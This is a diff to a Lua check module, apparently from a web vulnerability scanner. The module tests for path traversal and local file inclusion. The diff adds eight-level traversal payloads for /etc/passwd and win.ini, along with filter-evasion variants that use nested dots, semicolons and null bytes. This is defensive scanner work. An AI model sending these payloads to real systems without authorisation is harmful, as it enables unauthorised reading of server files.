@@ -1,7 +1,8 @@
 -- Active check: path traversal and local file inclusion (bn-3s39, plan 3.3).
 --
 -- The check asks only for two conventional, read-only operating-system files
--- through plain, URL-encoded, double-encoded and absolute path forms. It does
+-- through plain, URL-encoded, double-encoded and absolute path forms, and
+-- three filter-evasion forms (see PAYLOADS). It does
 -- not use a remote URL and it never writes. A status change is not evidence:
 -- a response must have the shape of /etc/passwd's root row or win.ini's
 -- [fonts]/[extensions] sections.
@@ -38,14 +39,35 @@ local KINDS = {
 
 -- Ordered so quick deployments find the common Unix form first. Every target
 -- has the four required forms; the labels, not the payloads, enter findings.
+--
+-- Depth (bn-35jk): the plain and encoded forms climb EIGHT levels. A path
+-- that is already at the root stays there (`..` above `/` is `/`), so eight
+-- levels read the same file from any starting depth up to eight and cost no
+-- extra request; two levels missed an application whose document root is
+-- five levels down (DVWA's `page`). Three more Unix forms follow the four
+-- required ones, for the filters that strip a pattern once (`....//`), that
+-- read `;` as the end of a path segment (`..;/`) and that add a file
+-- extension after the value (a trailing `%00` ends the name first). They
+-- raise the worst case from 10 requests per point to 13 (control, eleven
+-- probes, one confirmation).
+local UP = string.rep("../", 8)
+local UP_NESTED = string.rep("....//", 8)
+local UP_SEMI = string.rep("..;/", 8)
+local UP_WIN = string.rep("..\\", 8)
+local UP_WIN_ENC = string.rep("..%5C", 8)
+local UP_WIN_DBL = string.rep("..%255C", 8)
+
 local PAYLOADS = {
-  { kind = 1, variant = "plain", value = "../../etc/passwd" },
-  { kind = 1, variant = "url-encoded", value = "..%2F..%2Fetc%2Fpasswd" },
-  { kind = 1, variant = "double-encoded", value = "..%252F..%252Fetc%252Fpasswd" },
+  { kind = 1, variant = "plain", value = UP .. "etc/passwd" },
+  { kind = 1, variant = "url-encoded", value = string.rep("..%2F", 8) .. "etc%2Fpasswd" },
+  { kind = 1, variant = "double-encoded", value = string.rep("..%252F", 8) .. "etc%252Fpasswd" },
   { kind = 1, variant = "absolute", value = "/etc/passwd" },
-  { kind = 2, variant = "plain", value = "..\\..\\windows\\win.ini" },
-  { kind = 2, variant = "url-encoded", value = "..%5C..%5Cwindows%5Cwin.ini" },
-  { kind = 2, variant = "double-encoded", value = "..%255C..%255Cwindows%255Cwin.ini" },
+  { kind = 1, variant = "nested-dots", value = UP_NESTED .. "etc/passwd" },
+  { kind = 1, variant = "semicolon", value = UP_SEMI .. "etc/passwd" },
+  { kind = 1, variant = "null-byte", value = UP .. "etc/passwd%00" },
+  { kind = 2, variant = "plain", value = UP_WIN .. "windows\\win.ini" },
+  { kind = 2, variant = "url-encoded", value = UP_WIN_ENC .. "windows%5Cwin.ini" },
+  { kind = 2, variant = "double-encoded", value = UP_WIN_DBL .. "windows%255Cwin.ini" },
   { kind = 2, variant = "absolute", value = "C:\\Windows\\win.ini" },
 }
 
@@ -76,8 +98,8 @@ t.check.active{
   remediation = "Resolve paths beneath a fixed document root, reject absolute paths and parent segments after every decoding step, and select files by server-side identifiers rather than client-supplied paths.",
   profile = "standard",
   points = { "query", "body", "path", "cookie" },
-  -- Worst case: one control, all eight probes, then one confirmation.
-  payloads = { quick = 10, standard = 10, thorough = 10 },
+  -- Worst case: one control, all eleven probes, then one confirmation.
+  payloads = { quick = 13, standard = 13, thorough = 13 },
   baselines = 2,
 
   run = function(ctx)
